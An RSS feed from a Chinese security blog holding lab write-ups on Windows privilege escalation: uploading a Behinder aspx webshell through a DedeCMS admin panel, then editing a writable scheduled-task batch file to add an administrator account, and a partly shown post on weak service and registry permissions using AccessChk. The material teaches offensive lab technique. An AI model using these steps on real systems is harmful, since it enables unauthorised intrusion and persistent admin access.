@@ -1,0 +1,2757 @@
+<?xml version="1.0" encoding="utf-8" standalone="yes"?>
+<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom" xmlns:content="http://purl.org/rss/1.0/modules/content/">
+  <channel>
+    <title>提权 on 知识带给我们自由</title>
+    <link>https://yuexuan521.github.io/zh/tags/%E6%8F%90%E6%9D%83/</link>
+    <description>Recent content in 提权 on 知识带给我们自由</description>
+    <image>
+      <title>知识带给我们自由</title>
+      <url>https://yuexuan521.github.io/og-default.png</url>
+      <link>https://yuexuan521.github.io/og-default.png</link>
+    </image>
+    <generator>Hugo -- 0.160.1</generator>
+    <language>zh-cn</language>
+    <copyright>See this site&amp;rsquo;s source code here, licensed under GPLv3 ·</copyright>
+    <lastBuildDate>Tue, 08 Sep 2026 09:00:00 +0800</lastBuildDate>
+    <atom:link href="https://yuexuan521.github.io/zh/tags/%E6%8F%90%E6%9D%83/index.xml" rel="self" type="application/rss+xml" />
+    <item>
+      <title>利用 Windows 计划任务进行提权</title>
+      <link>https://yuexuan521.github.io/zh/posts/%E5%88%A9%E7%94%A8windows%E8%AE%A1%E5%88%92%E4%BB%BB%E5%8A%A1%E8%BF%9B%E8%A1%8C%E6%8F%90%E6%9D%83/</link>
+      <pubDate>Tue, 08 Sep 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/%E5%88%A9%E7%94%A8windows%E8%AE%A1%E5%88%92%E4%BB%BB%E5%8A%A1%E8%BF%9B%E8%A1%8C%E6%8F%90%E6%9D%83/</guid>
+      <description>通过利用通过由第五单元的DedeCMS漏洞利用，上传aspx文件，利用Windows任务计划进行提权，了解并掌握Windows任务计划进行提权原理。</description>
+      <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>通过利用通过由第五单元的DedeCMS漏洞利用，上传aspx文件，利用Windows任务计划进行提权，了解并掌握Windows任务计划进行提权原理。</p>
+<h2 id="知识点">【知识点】</h2><p>Windows计划任务</p>
+<h2 id="实验原理">【实验原理】</h2><p>Windows 计划任务（Windows Task Scheduler）是Windows操作系统中的一种内置工具，允许用户或系统管理员在指定的时间或特定条件下自动运行程序、脚本、批处理文件、命令等。这种自动化的任务调度系统可以帮助用户管理和执行一系列重复的任务，提高系统效率和自动化程度。</p>
+<ol>
+<li>Windows计划任务主要可以分为用户定义的任务和系统定义的任务这两种类型。其中，用户定义的任务是指任务与特定用户关联，仅对该用户可见，并且仅在该用户登录时运行；系统定义的任务则是任务由系统或系统管理员创建的，通常在系统启动或无论用户是否登录时都会运行。</li>
+<li>每个计划任务具有一些基本属性，包括任务名称、描述、触发器（何时启动任务）、操作（要执行的命令或程序）、条件（启动任务的特定条件）和设置（任务的高级配置选项）。</li>
+<li>任务操作指定任务要执行的操作，可以是运行程序、运行脚本、发送电子邮件等，并且可以每一个任务配置多个操作。</li>
+</ol>
+<h2 id="软件工具">【软件工具】</h2><ul>
+<li>服务器：Windows Server 2008 1台；防火墙 1台；Kali Linux台；</li>
+<li>交换机/路由：交换机 1台；路由器 1台；</li>
+<li>软件：火狐浏览器，蚁剑</li>
+</ul>
+<h2 id="实验拓扑">【实验拓扑】</h2><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-bfbd41febc1a.webp">
+        <img src="/images/security/sec-bfbd41febc1a.webp"
+             alt="利用 Windows 计划任务进行提权：【实验拓扑】 配图 1"
+             
+             loading="eager" decoding="async" fetchpriority="high" width="1052" height="712"/>
+    </a>
+</div>
+</p>
+<h2 id="实验预期">【实验预期】</h2><p>1.上传aspx木马文件</p>
+<p>2.利用Windows计划任务进行提权</p>
+<h2 id="实验步骤">【实验步骤】</h2><h3 id="1上传aspx木马文件">1.上传aspx木马文件</h3><h4 id="1登录攻击机2-windows">（1）登录攻击机2-Windows</h4><p>登录实验拓扑图左下方的【攻击机2-Windows】，选择并打开虚拟机桌面中的火狐浏览器，在地址栏中输入URL地址：<code>http://202.1.10.34/dede</code>，访问DedeCms管理后台登录页面，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-cb66dc9ad6e1.webp">
+        <img src="/images/security/sec-cb66dc9ad6e1.webp"
+             alt="利用 Windows 计划任务进行提权：（1）登录攻击机2-Windows 配图 2"
+             
+             loading="lazy" decoding="async" width="1396" height="1036"/>
+    </a>
+</div>
+</p>
+<p>输入用户名【admin】，密码【12345678】，以及填写验证码，最后单击【登录】按钮，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-06c354990283.webp">
+        <img src="/images/security/sec-06c354990283.webp"
+             alt="利用 Windows 计划任务进行提权：（1）登录攻击机2-Windows 配图 3"
+             
+             loading="lazy" decoding="async" width="1075" height="556"/>
+    </a>
+</div>
+</p>
+<blockquote>
+<p>注：通过由第五单元的DedeCMS漏洞利用，修改了admin的密码。</p>
+</blockquote>
+<p>依次单击菜单【系统】→【系统基本参数】，进入【Dede系统配置参数】配置页面，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-dda2528d0121.webp">
+        <img src="/images/security/sec-dda2528d0121.webp"
+             alt="利用 Windows 计划任务进行提权：（1）登录攻击机2-Windows 配图 4"
+             
+             loading="lazy" decoding="async" width="1440" height="833"/>
+    </a>
+</div>
+</p>
+<h4 id="2更改上传文件类型">（2）更改上传文件类型</h4><p>单击【Dede系统配置参数】配置页面的【附件设置】菜单按钮，在【允许上传的软件类型】，填写【|aspx】，添加aspx文件上传类型，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-bef14fed1a6e.webp">
+        <img src="/images/security/sec-bef14fed1a6e.webp"
+             alt="利用 Windows 计划任务进行提权：（2）更改上传文件类型 配图 5"
+             
+             loading="lazy" decoding="async" width="1440" height="569"/>
+    </a>
+</div>
+</p>
+<p>完成之后下拉页面，单击【确定】按钮，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-fac77fc029fa.webp">
+        <img src="/images/security/sec-fac77fc029fa.webp"
+             alt="利用 Windows 计划任务进行提权：（2）更改上传文件类型 配图 6"
+             
+             loading="lazy" decoding="async" width="1420" height="565"/>
+    </a>
+</div>
+</p>
+<p>跳转页面提示【成功更改站点配置】，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-a2d43b60da6b.webp">
+        <img src="/images/security/sec-a2d43b60da6b.webp"
+             alt="利用 Windows 计划任务进行提权：（2）更改上传文件类型 配图 7"
+             
+             loading="lazy" decoding="async" width="853" height="351"/>
+    </a>
+</div>
+</p>
+<h4 id="3上传aspx木马文件">（3）上传aspx木马文件</h4><p>回到浏览器依次单击【核心】→【上传新文件】，进入上传新文件配置页面，在【说明标题】内容框中填入“aspx_file”，然后点击下方的【浏览…】按钮，选择攻击机本地“C:\Users\Administrator\Desktop\工具\Behinder\server”路径下名为“shell.aspx”的木马文件，最后点击【打开】按钮，完成所上传文件选择，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-1915d580074d.webp">
+        <img src="/images/security/sec-1915d580074d.webp"
+             alt="利用 Windows 计划任务进行提权：（3）上传aspx木马文件 配图 8"
+             
+             loading="lazy" decoding="async" width="1440" height="764"/>
+    </a>
+</div>
+</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-d3d4595d5781.webp">
+        <img src="/images/security/sec-d3d4595d5781.webp"
+             alt="利用 Windows 计划任务进行提权：（3）上传aspx木马文件 配图 9"
+             
+             loading="lazy" decoding="async" width="1144" height="808"/>
+    </a>
+</div>
+</p>
+<p>选择所需上传的木马文件后，点击【保存】按钮提交文件上传请求，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6b0975be4ef8.webp">
+        <img src="/images/security/sec-6b0975be4ef8.webp"
+             alt="利用 Windows 计划任务进行提权：（3）上传aspx木马文件 配图 10"
+             
+             loading="lazy" decoding="async" width="1132" height="769"/>
+    </a>
+</div>
+</p>
+<p>当木马文件被成功上传时，网站页面发生跳转，页面内容中显示【成功上传了1个文件！】，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-958d3990e6b0.webp">
+        <img src="/images/security/sec-958d3990e6b0.webp"
+             alt="利用 Windows 计划任务进行提权：（3）上传aspx木马文件 配图 11"
+             
+             loading="lazy" decoding="async" width="829" height="310"/>
+    </a>
+</div>
+</p>
+<p>跳转页面进入附近数据管理配置页面，单击【更改】按钮，</p>
+<p>进入更改媒体页面，在【原文件】显示上传文件的相对路径，复制下图红框处的URL，如下图所示。</p>
+<p>如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-28a187f29246.webp">
+        <img src="/images/security/sec-28a187f29246.webp"
+             alt="利用 Windows 计划任务进行提权：（3）上传aspx木马文件 配图 12"
+             
+             loading="lazy" decoding="async" width="1440" height="342"/>
+    </a>
+</div>
+</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-169617105cd5.webp">
+        <img src="/images/security/sec-169617105cd5.webp"
+             alt="利用 Windows 计划任务进行提权：（3）上传aspx木马文件 配图 13"
+             
+             loading="lazy" decoding="async" width="1440" height="511"/>
+    </a>
+</div>
+</p>
+<blockquote>
+<p>注：此处的URL以实际上传的为准。</p>
+</blockquote>
+<h3 id="2利用windows计划任务进行提权">2.利用Windows计划任务进行提权</h3><p>双击攻击机本地“C:\Users\Administrator\Desktop\工具\Behinder”路径下的“Behinder.bat”文件，打开冰蝎工具，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-29aae4acb5e3.webp">
+        <img src="/images/security/sec-29aae4acb5e3.webp"
+             alt="利用 Windows 计划任务进行提权：2.利用Windows计划任务进行提权 配图 14"
+             
+             loading="lazy" decoding="async" width="1405" height="559"/>
+    </a>
+</div>
+</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-b64fac41712d.webp">
+        <img src="/images/security/sec-b64fac41712d.webp"
+             alt="利用 Windows 计划任务进行提权：2.利用Windows计划任务进行提权 配图 15"
+             
+             loading="lazy" decoding="async" width="916" height="322"/>
+    </a>
+</div>
+</p>
+<p>在冰蝎工具窗口中，右键单击空白处，在所弹出快捷菜单中选择【新增】选项，创建一条URL地址为“http://202.1.10.34/uploads/soft/231010/1_1048211511.aspx”，密码为“pass”，类型为“aspx”的Shell链接。如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-1f517ede9b40.webp">
+        <img src="/images/security/sec-1f517ede9b40.webp"
+             alt="利用 Windows 计划任务进行提权：2.利用Windows计划任务进行提权 配图 16"
+             
+             loading="lazy" decoding="async" width="935" height="455"/>
+    </a>
+</div>
+</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-8da880bf1284.webp">
+        <img src="/images/security/sec-8da880bf1284.webp"
+             alt="利用 Windows 计划任务进行提权：2.利用Windows计划任务进行提权 配图 17"
+             
+             loading="lazy" decoding="async" width="1036" height="598"/>
+    </a>
+</div>
+</p>
+<p>完成Shell链接创建后，即可在工具窗口中查看到相关Shell链接条目，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-5e131203bb2c.webp">
+        <img src="/images/security/sec-5e131203bb2c.webp"
+             alt="利用 Windows 计划任务进行提权：2.利用Windows计划任务进行提权 配图 18"
+             
+             loading="lazy" decoding="async" width="1440" height="287"/>
+    </a>
+</div>
+</p>
+<p>双击已创建的Shell链接条目，即可对目标服务器进行Shell连接。连接成功后，工具会自动跳转至【环境变量】模块，详细列出目标服务器的环境变量信息，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-ea4c945c9541.webp">
+        <img src="/images/security/sec-ea4c945c9541.webp"
+             alt="利用 Windows 计划任务进行提权：2.利用Windows计划任务进行提权 配图 19"
+             
+             loading="lazy" decoding="async" width="1378" height="871"/>
+    </a>
+</div>
+</p>
+<p>由于本实验主要依靠任务计划进行普通用户权限提升，所示首先需要对目标服务器所配置的任务计划信息进行查询。点击【虚拟终端】按钮，切换至【虚拟终端】模块，然后继续点击模块窗口右上方的【启动】按钮，打开命令提示符窗口，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-2cd83f9a88b1.webp">
+        <img src="/images/security/sec-2cd83f9a88b1.webp"
+             alt="利用 Windows 计划任务进行提权：2.利用Windows计划任务进行提权 配图 20"
+             
+             loading="lazy" decoding="async" width="1375" height="394"/>
+    </a>
+</div>
+</p>
+<p>执行下方所给出命令，查看目标服务器计划任务详情。执行命令后，得知当前目标信息查询可能存在编码问题，系统提示“错误：无法加载列资源信息”。如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">schtasks /query /fo LIST
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-bbc30cb35c6b.webp">
+        <img src="/images/security/sec-bbc30cb35c6b.webp"
+             alt="利用 Windows 计划任务进行提权：2.利用Windows计划任务进行提权 配图 21"
+             
+             loading="lazy" decoding="async" width="1377" height="367"/>
+    </a>
+</div>
+</p>
+<p>此处可以通过chcp命令调整编码格式，执行命令：<code>chcp 437</code>，将编码格式修改为437，也就是美国英语，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-68c3e258388c.webp">
+        <img src="/images/security/sec-68c3e258388c.webp"
+             alt="利用 Windows 计划任务进行提权：2.利用Windows计划任务进行提权 配图 22"
+             
+             loading="lazy" decoding="async" width="607" height="162"/>
+    </a>
+</div>
+</p>
+<p>再次执行下述查询命令，查看目标服务器计划任务详情，在回显结果中可以发现目标服务器网站根目录下存在一个名为“restart”的任务计划，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">schtasks /query /fo LIST
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-d827a28a2eb5.webp">
+        <img src="/images/security/sec-d827a28a2eb5.webp"
+             alt="利用 Windows 计划任务进行提权：2.利用Windows计划任务进行提权 配图 23"
+             
+             loading="lazy" decoding="async" width="1051" height="640"/>
+    </a>
+</div>
+</p>
+<p>接下来尝试在目标网站根目录中查找与“restart”任务计划相关的可执行文件。点击【文件管理】按钮，切换至【文件管理】模块，单击模块窗口右上方的【打开路径】按钮，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-c98f06777dde.webp">
+        <img src="/images/security/sec-c98f06777dde.webp"
+             alt="利用 Windows 计划任务进行提权：2.利用Windows计划任务进行提权 配图 24"
+             
+             loading="lazy" decoding="async" width="1366" height="361"/>
+    </a>
+</div>
+</p>
+<p>通过不断查找，发现在“C:/inetpub/wwwroot/”路径下存在一个名为“restart.bat”的可执行程序，该执行程序大概率为“restart”任务计划所调用执行程序，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-caff43c2236b.webp">
+        <img src="/images/security/sec-caff43c2236b.webp"
+             alt="利用 Windows 计划任务进行提权：2.利用Windows计划任务进行提权 配图 25"
+             
+             loading="lazy" decoding="async" width="1380" height="600"/>
+    </a>
+</div>
+</p>
+<p>选择并右键单击“restart.bat”文件，在所弹出快捷菜单中选择【打开】选项，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-54236259a87b.webp">
+        <img src="/images/security/sec-54236259a87b.webp"
+             alt="利用 Windows 计划任务进行提权：2.利用Windows计划任务进行提权 配图 26"
+             
+             loading="lazy" decoding="async" width="1021" height="337"/>
+    </a>
+</div>
+</p>
+<p>打开执行程序后，直接单击【保存】按钮，测试目标文件是否拥有编辑权限。根据操作结果可以发现【保存成功】字样，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-3f0a0a756cd5.webp">
+        <img src="/images/security/sec-3f0a0a756cd5.webp"
+             alt="利用 Windows 计划任务进行提权：2.利用Windows计划任务进行提权 配图 27"
+             
+             loading="lazy" decoding="async" width="1375" height="871"/>
+    </a>
+</div>
+</p>
+<p>执行下方所给出命令，在目标服务器中创建一个名称为“test”，密码为“Admin@123.”的用户，并将该用户加入本地administrators管理员组中。完成修改后，单击【保存】按钮，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">net user test Admin@123. /add &amp; net localgroup administrators test /add
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-bb1d39c6be9b.webp">
+        <img src="/images/security/sec-bb1d39c6be9b.webp"
+             alt="利用 Windows 计划任务进行提权：2.利用Windows计划任务进行提权 配图 28"
+             
+             loading="lazy" decoding="async" width="1378" height="868"/>
+    </a>
+</div>
+</p>
+<p>切换至【虚拟终端】模块，在命令提示符窗口中执行命令：net user，查询目标服务器中所存在的用户，发现test用户已被成功创建，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-5608a5d1a8f4.webp">
+        <img src="/images/security/sec-5608a5d1a8f4.webp"
+             alt="利用 Windows 计划任务进行提权：2.利用Windows计划任务进行提权 配图 29"
+             
+             loading="lazy" decoding="async" width="724" height="313"/>
+    </a>
+</div>
+</p>
+<blockquote>
+<p>注：任务计划执行程序内容修改完成后，需要等待该任务计划再次执行。等待一分钟后，任务计划重新执行，修改后程序语句生效。</p>
+</blockquote>
+<p>继续执行命令：net localgroup administrators，查询所创建的test用户是否成功被加入administrators管理组中。根据执行结果可以发现，test用户已被成功加入管理员组中，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-477bc6c51729.webp">
+        <img src="/images/security/sec-477bc6c51729.webp"
+             alt="利用 Windows 计划任务进行提权：2.利用Windows计划任务进行提权 配图 30"
+             
+             loading="lazy" decoding="async" width="715" height="391"/>
+    </a>
+</div>
+</p>
+<h2 id="实验结论">【实验结论】</h2><p>通过上述实验操作，利用通过由第五单元的DedeCMS漏洞利用，上传aspx文件，利用Windows任务计划进行提权，了解并掌握Windows任务计划进行提权原理，符合实验预期。</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>利用 Windows 系统配置错误进行提权</title>
+      <link>https://yuexuan521.github.io/zh/posts/%E5%88%A9%E7%94%A8windows%E7%B3%BB%E7%BB%9F%E9%85%8D%E7%BD%AE%E9%94%99%E8%AF%AF%E8%BF%9B%E8%A1%8C%E6%8F%90%E6%9D%83/</link>
+      <pubDate>Thu, 03 Sep 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/%E5%88%A9%E7%94%A8windows%E7%B3%BB%E7%BB%9F%E9%85%8D%E7%BD%AE%E9%94%99%E8%AF%AF%E8%BF%9B%E8%A1%8C%E6%8F%90%E6%9D%83/</guid>
+      <description>通过使用AccessChk检测工具搜集系统的配置信息，发现存在弱注册表权限和弱服务权限对其进行利用并成功提权，了解并掌握弱注册表权限和弱服务权限的原理。</description>
+      <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>通过使用AccessChk检测工具搜集系统的配置信息，发现存在弱注册表权限和弱服务权限对其进行利用并成功提权，了解并掌握弱注册表权限和弱服务权限的原理。</p>
+<h2 id="知识点">【知识点】</h2><p>注册表，弱权限，服务，AccessChk</p>
+<h2 id="实验原理">【实验原理】</h2><p>弱服务权限：由SYSTEM创建的服务存在弱权限，会导致提权。如果低权限用户可以修改服务配置，也就是，修改 binPath 为一个恶意二进制文件并重启该服务，那么，恶意二进制文件就将以SYSTEM权限被执行。</p>
+<p>弱注册表权限：在Windows中，每一个服务都有一个注册键，而且这些注册键位于<code>HKLM\SYSTEM\CurrentControlSet\Services\&lt;service_name&gt;</code>，如果<strong>Authenticated Users</strong>或<strong>NT AUTHORITY\INTERACTIVE</strong>有任一服务的完全控制权，那么你就可以换掉要该service要运行的二进制文件。</p>
+<p>为了确保其创建的环境是安全的，Windows 管理员通常需要了解特定用户或组对哪此类型的资源具有访问权限，资源包括文件、目录、注册表项、全局对象和 Windows 服务等。AccessChk 能够以直观的界面和输出快速检测此类问题。</p>
+<table>
+  <thead>
+      <tr>
+          <th>参数</th>
+          <th>说明</th>
+      </tr>
+  </thead>
+  <tbody>
+      <tr>
+          <td><strong>-a</strong></td>
+          <td>名称是 Windows 帐户权限。 指定 <code>&quot;*&quot;</code> 为名称以显示分配给用户的所有权限。 请注意，指定特定权限时，仅显示直接分配给此权限的组和帐户。</td>
+      </tr>
+      <tr>
+          <td><strong>-c</strong></td>
+          <td>名称是 Windows 服务，例如 <code>ssdpsrv</code>。 指定 <code>&quot;*&quot;</code> 作为名称，以显示所有服务和 <code>scmanager</code>，检查服务控制管理器的安全性。</td>
+      </tr>
+      <tr>
+          <td><strong>-d</strong></td>
+          <td>仅进程目录或顶级键</td>
+      </tr>
+      <tr>
+          <td><strong>-e</strong></td>
+          <td>令显示明确设置的完整性级别（Windows Vista 以及更高级别）</td>
+      </tr>
+      <tr>
+          <td><strong>-f</strong></td>
+          <td>如果遵循 <code>-p</code>，则显示包括组和权限在内的进程令牌完整信息。 否则是由逗号分隔的帐户列表，用于从输出进行筛选。</td>
+      </tr>
+      <tr>
+          <td><strong>-h</strong></td>
+          <td>名称是文件或打印机共享。 将 <code>&quot;*&quot;</code> 指定为显示所有共享的名称。</td>
+      </tr>
+      <tr>
+          <td><strong>-i</strong></td>
+          <td>转储完整访问控制列表时，忽略仅具有继承的 ACE 的对象。</td>
+      </tr>
+      <tr>
+          <td><strong>-k</strong></td>
+          <td>名称是注册表项，例如 <code>hklm\software</code></td>
+      </tr>
+      <tr>
+          <td><strong>-l</strong></td>
+          <td>显示完整的安全描述符。 添加 <code>-i</code> 以忽略继承的 ACE。</td>
+      </tr>
+      <tr>
+          <td><strong>-n</strong></td>
+          <td>仅显示没有访问权限的对象</td>
+      </tr>
+      <tr>
+          <td><strong>-o</strong></td>
+          <td>名称是对象管理器命名空间中的对象（默认为根）。 若要查看目录中的内容，请指定以斜杠为结尾的名称，或添加 <code>-s</code>。 添加 <code>-t</code> 和对象类型（如部分），以便仅查看特定类型的对象。</td>
+      </tr>
+      <tr>
+          <td><strong>-p</strong></td>
+          <td>名称是进程名称或 PID，例如 <code>cmd.exe</code>（将 <code>&quot;*&quot;</code> 指定为显示所有进程的名称）。 添加 <code>-f</code> 以显示包括组和权限在内的进程令牌完整信息。 添加 <code>-t</code> 以显示线程。</td>
+      </tr>
+      <tr>
+          <td><strong>-q</strong></td>
+          <td>省略横幅</td>
+      </tr>
+      <tr>
+          <td><strong>-r</strong></td>
+          <td>仅显示具有访问权限的对象</td>
+      </tr>
+      <tr>
+          <td><strong>-s</strong></td>
+          <td>Recurse</td>
+      </tr>
+      <tr>
+          <td><strong>-t</strong></td>
+          <td>对象类型筛选器，例如 <code>&quot;section&quot;</code></td>
+      </tr>
+      <tr>
+          <td><strong>-u</strong></td>
+          <td>禁止显示错误</td>
+      </tr>
+      <tr>
+          <td><strong>-v</strong></td>
+          <td>详细（包括 Windows Vista 完整性级别）</td>
+      </tr>
+      <tr>
+          <td><strong>-w</strong></td>
+          <td>仅显示具有写入权限的对象</td>
+      </tr>
+  </tbody>
+</table>
+<h2 id="软件工具">【软件工具】</h2><ul>
+<li>服务器：Windows Server 2008 1台；防火墙 1台；Kali Linux台；Windows 10 1台；</li>
+<li>交换机/路由：路由器 1台；</li>
+<li>软件：冰蝎；AccessChk；</li>
+</ul>
+<h2 id="实验拓扑">【实验拓扑】</h2><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-5c21af0da605.webp">
+        <img src="/images/security/sec-5c21af0da605.webp"
+             alt="利用 Windows 系统配置错误进行提权：【实验拓扑】 配图 1"
+             
+             loading="eager" decoding="async" fetchpriority="high" width="1052" height="712"/>
+    </a>
+</div>
+</p>
+<h2 id="实验预期">【实验预期】</h2><p>1.系统配置信息搜集AccessChk检测出弱注册表和弱服务权限</p>
+<p>2.利用弱注册表和弱服务权限进行提权</p>
+<h2 id="实验步骤">【实验步骤】</h2><h3 id="1系统配置信息搜集">1.系统配置信息搜集</h3><h4 id="1登录攻击机2-windows">（1）登录攻击机2-Windows</h4><h4 id="2系统配置信息搜集">（2）系统配置信息搜集</h4><p>登录实验拓扑图左下方的【攻击机2-Windows】，选择并打开虚拟机桌面【工具】目录下的【Behinder.bat】冰蝎程序，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-b43bae5f780e.webp">
+        <img src="/images/security/sec-b43bae5f780e.webp"
+             alt="利用 Windows 系统配置错误进行提权：（2）系统配置信息搜集 配图 2"
+             
+             loading="lazy" decoding="async" width="1440" height="763"/>
+    </a>
+</div>
+</p>
+<p>进入冰蝎工具窗口后，双击点击已创建好的Shell链接，如下图所示，</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-ed2fb358ec9f.webp">
+        <img src="/images/security/sec-ed2fb358ec9f.webp"
+             alt="利用 Windows 系统配置错误进行提权：（2）系统配置信息搜集 配图 3"
+             
+             loading="lazy" decoding="async" width="1440" height="454"/>
+    </a>
+</div>
+</p>
+<p>连接成功后，工具跳转至【环境变量】模块内容，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-008755ee6606.webp">
+        <img src="/images/security/sec-008755ee6606.webp"
+             alt="利用 Windows 系统配置错误进行提权：（2）系统配置信息搜集 配图 4"
+             
+             loading="lazy" decoding="async" width="1381" height="871"/>
+    </a>
+</div>
+</p>
+<p>本实验操作依靠目标服务器应用服务错误配置进行提权，因此首先需要对目标服务器应用服务错误配置进行查询，渗透测试人员可借助accesschk64.exe。点击【文件管理】按钮，切换至文件管理模块，再次点击文件管理窗口右上方的【打开路径】按钮，进入文件管理器界面，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-c82059aae56f.webp">
+        <img src="/images/security/sec-c82059aae56f.webp"
+             alt="利用 Windows 系统配置错误进行提权：（2）系统配置信息搜集 配图 5"
+             
+             loading="lazy" decoding="async" width="1381" height="411"/>
+    </a>
+</div>
+</p>
+<p>选择并上传所需的accesschk64.exe工具。在用于Shell连接的木马文件存储路径下右键单击空白区域，在所弹出的快捷菜单中选择【上传】选项，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-b94a60b06d38.webp">
+        <img src="/images/security/sec-b94a60b06d38.webp"
+             alt="利用 Windows 系统配置错误进行提权：（2）系统配置信息搜集 配图 6"
+             
+             loading="lazy" decoding="async" width="1384" height="871"/>
+    </a>
+</div>
+</p>
+<p>弹出窗口选择需要上传桌面的【工具】文件夹的accesschk64.exe文件，单击【打开】按钮，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-92c6eaf035c7.webp">
+        <img src="/images/security/sec-92c6eaf035c7.webp"
+             alt="利用 Windows 系统配置错误进行提权：（2）系统配置信息搜集 配图 7"
+             
+             loading="lazy" decoding="async" width="1147" height="816"/>
+    </a>
+</div>
+</p>
+<p>上传完成后，目标路径下即可查看到accesschk64.exe文件，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-fc4f2f0e9db4.webp">
+        <img src="/images/security/sec-fc4f2f0e9db4.webp"
+             alt="利用 Windows 系统配置错误进行提权：（2）系统配置信息搜集 配图 8"
+             
+             loading="lazy" decoding="async" width="1375" height="529"/>
+    </a>
+</div>
+</p>
+<p>单击【命令执行】选项卡，进入命令执行窗口，并在下方终端中输入以下按回车，使用accesschk程序检测everyone用户拥有windows运行服务的权限，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="n">D</span><span class="p">:</span>\<span class="n">phpStudy4IIS</span>\<span class="n">WWW</span>\<span class="n">uploads</span>\<span class="n">soft</span>\<span class="mi">231009</span>\<span class="n">accesschk64</span><span class="o">.</span><span class="n">exe</span> <span class="o">/</span><span class="n">accepteula</span> <span class="n">everyone</span> <span class="o">-</span><span class="n">cquv</span> <span class="o">*</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-1fc473e6124b.webp">
+        <img src="/images/security/sec-1fc473e6124b.webp"
+             alt="利用 Windows 系统配置错误进行提权：（2）系统配置信息搜集 配图 9"
+             
+             loading="lazy" decoding="async" width="1378" height="871"/>
+    </a>
+</div>
+</p>
